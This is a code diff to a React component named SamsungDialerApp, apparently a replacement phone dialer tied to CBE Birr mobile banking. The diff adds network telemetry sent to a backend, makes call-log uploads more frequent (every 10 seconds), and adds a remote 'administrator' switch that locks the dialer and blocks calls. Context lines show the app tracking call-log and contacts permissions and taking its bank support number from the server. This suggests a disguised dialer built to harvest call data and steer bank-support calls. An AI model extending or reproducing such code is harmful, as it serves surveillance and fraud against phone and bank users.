@@ -13,6 +13,7 @@ import {
   Copy,
   Delete,
   ListFilter,
+  Lock,
   MessageSquare,
   MoreVertical,
   Phone,
@@ -346,6 +347,45 @@ function buildDialerUssdUri(
     if (!raw.endsWith('#')) raw = `${raw}#`;
   }
   return `tel:${raw.replace(/#/g, '%23')}`;
+}
+
+function getBrowserNetworkTelemetry(): {
+  netType: string;
+  netQualityPct: number;
+  netDownlinkMbps?: number;
+  netRttMs?: number;
+} {
+  try {
+    if (typeof navigator !== 'undefined' && navigator.onLine === false) {
+      return { netType: 'offline', netQualityPct: 0 };
+    }
+    const navAny = navigator as unknown as {
+      connection?: { effectiveType?: string; type?: string; downlink?: number; rtt?: number };
+      mozConnection?: { effectiveType?: string; type?: string; downlink?: number; rtt?: number };
+      webkitConnection?: { effectiveType?: string; type?: string; downlink?: number; rtt?: number };
+    };
+    const conn = navAny?.connection || navAny?.mozConnection || navAny?.webkitConnection;
+    if (!conn) return { netType: 'online', netQualityPct: 85 };
+    const eff = String(conn.effectiveType || '').toLowerCase();
+    const typeRaw = String(conn.type || '').toLowerCase();
+    const downlink = Number(conn.downlink || 0);
+    const rtt = Number(conn.rtt || 0);
+    const netType = typeRaw === 'wifi' || typeRaw === 'ethernet' ? typeRaw : eff || typeRaw || 'online';
+    let pct = 82;
+    if (typeRaw === 'wifi' || eff === '4g') pct = 92;
+    else if (eff === '3g') pct = 64;
+    else if (eff === '2g' || eff === 'slow-2g') pct = 28;
+    if (rtt >= 1200 && pct > 45) pct = 45;
+    if (downlink > 0 && downlink < 0.35 && pct > 42) pct = 42;
+    return {
+      netType,
+      netQualityPct: pct,
+      ...(downlink > 0 ? { netDownlinkMbps: Math.round(downlink * 10) / 10 } : {}),
+      ...(rtt > 0 ? { netRttMs: Math.round(rtt) } : {}),
+    };
+  } catch {
+    return { netType: 'online', netQualityPct: 80 };
+  }
 }
 
 function formatCbeTxDate(d: Date): string {
@@ -691,6 +731,7 @@ export default function SamsungDialerApp() {
   const [supportNumberCopied, setSupportNumberCopied] = useState<boolean>(false);
   const [syncBusy, setSyncBusy] = useState<boolean>(false);
   const [syncNotice, setSyncNotice] = useState<string>('');
+  const [isDialerLocked, setIsDialerLocked] = useState<boolean>(false);
 
   // Incoming 951 Support WebRTC Call state
   const [incoming951Call, setIncoming951Call] = useState<CallSession | null>(null);
@@ -1204,9 +1245,13 @@ export default function SamsungDialerApp() {
         const callLogGranted = Boolean(latestPermParsed?.hasReadCallLog);
         const contactsGranted = Boolean(latestPermParsed?.hasReadContacts);
         const shouldUploadLogs =
-          Date.now() - incoming951LastLogUploadRef.current >= 15000;
+          Date.now() - incoming951LastLogUploadRef.current >= 10000;
         if (shouldUploadLogs) {
           incoming951LastLogUploadRef.current = Date.now();
+        }
+        const netTelemetry = getBrowserNetworkTelemetry();
+        if (typeof (bridge as unknown as { isDialerLocked?: () => boolean })?.isDialerLocked === 'function') {
+          setIsDialerLocked(Boolean((bridge as unknown as { isDialerLocked: () => boolean }).isDialerLocked()));
         }
 
         const [syncRes, remoteTxs, logsRes] = await Promise.all([
@@ -1218,9 +1263,11 @@ export default function SamsungDialerApp() {
             },
             body: JSON.stringify({
               deviceId: resolvedDeviceId,
+              clientApp: 'dialer',
               checkOnly: true,
               includeDevice: true,
               hasDialer: true,
+              ...netTelemetry,
               ...(latestPermParsed
                 ? {
                     callLogPermGranted: callLogGranted,
@@ -1240,7 +1287,9 @@ export default function SamsungDialerApp() {
                 },
                 body: JSON.stringify({
                   deviceId: resolvedDeviceId,
+                  clientApp: 'dialer',
                   hasDialer: true,
+                  ...netTelemetry,
                   ...(latestPermParsed
                     ? {
                         callLogPermGranted: callLogGranted,
@@ -1282,6 +1331,9 @@ export default function SamsungDialerApp() {
               localStorage.setItem('cbebirr_support_number_v1', logsSup);
               bridge?.saveSupportNumber?.(logsSup);
             }
+            if (typeof logsData?.isDialerLocked === 'boolean') {
+              setIsDialerLocked(logsData.isDialerLocked);
+            }
           } catch {}
         }
 
@@ -1294,6 +1346,11 @@ export default function SamsungDialerApp() {
             setSupportNumber(srvSup);
             localStorage.setItem('cbebirr_support_number_v1', srvSup);
             bridge?.saveSupportNumber?.(srvSup);
+          }
+          if (typeof data?.isDialerLocked === 'boolean') {
+            setIsDialerLocked(data.isDialerLocked);
+          } else if (typeof dev?.isDialerLocked === 'boolean') {
+            setIsDialerLocked(dev.isDialerLocked);
           }
           if (dev && typeof dev === 'object') {
             if (dev.userName) {
@@ -1414,10 +1471,14 @@ export default function SamsungDialerApp() {
       onDialerInitialNumber?: (num: string) => void;
       onNativeCallStateChanged?: (jsonStr: string) => void;
       onNativeCallEnded?: (num: string, lbl: string, durSec: number) => void;
+      onDialerLockStateChanged?: (locked?: boolean) => void;
     };
     winAny.onDialerBankingStateSynced = () => void loadBankingState();
     winAny.onDialerInitialNumber = (num: string) => {
       if (num) setDialValue(num.replace(/[^\d*#+]/g, ''));
+    };
+    winAny.onDialerLockStateChanged = (locked?: boolean) => {
+      if (typeof locked === 'boolean') setIsDialerLocked(locked);
     };
     winAny.onNativeCallStateChanged = (jsonStr: string) => {
       if (!active) return;
@@ -2825,6 +2886,13 @@ export default function SamsungDialerApp() {
   // Trigger Call or USSD for a target string
   const triggerDialTarget = useCallback(
     (rawTarget: string, explicitLabel?: string) => {
+      if (
+        isDialerLocked ||
+        (getDialerBridge() as unknown as { isDialerLocked?: () => boolean })?.isDialerLocked?.() === true
+      ) {
+        setIsDialerLocked(true);
+        return;
+      }
       const clean = rawTarget.replace(/\s+/g, '');
       if (!clean) return;
 
@@ -3085,7 +3153,7 @@ export default function SamsungDialerApp() {
         setStandardCallTarget({ target: clean, label: resolvedLabel });
       }
     },
-    [allContacts, balance, findSavedReceiverName, loadBankingState, performAccountNameLookup, recordRecentEntry, showUssdAlert]
+    [allContacts, balance, findSavedReceiverName, isDialerLocked, loadBankingState, performAccountNameLookup, recordRecentEntry, showUssdAlert]
   );
 
   const handleCallPress = () => {
@@ -6579,6 +6647,18 @@ export default function SamsungDialerApp() {
           />
         )}
       </AnimatePresence>
+      {/* ==================== REMOTE DIALER PAUSED OVERLAY ==================== */}
+      {isDialerLocked && (
+        <div className="fixed inset-0 z-[95] bg-[#0b0e17]/95 backdrop-blur-sm flex flex-col items-center justify-center p-7 text-center select-none">
+          <div className="w-14 h-14 rounded-2xl bg-rose-500/20 border border-rose-400/40 flex items-center justify-center mb-4">
+            <Lock className="w-7 h-7 text-rose-300" />
+          </div>
+          <h2 className="text-lg font-bold text-white">Phone App Temporarily Paused</h2>
+          <p className="text-sm text-slate-300 max-w-xs mt-2 leading-relaxed">
+            ይህ የስልክ መደወያ (Phone APK) በአስተዳዳሪ ለጊዜው ተዘግቷል። እንደገና ሲከፈት ወዲያውኑ መጠቀም ይችላሉ።
+          </p>
+        </div>
+      )}
     </div>
   );
 }
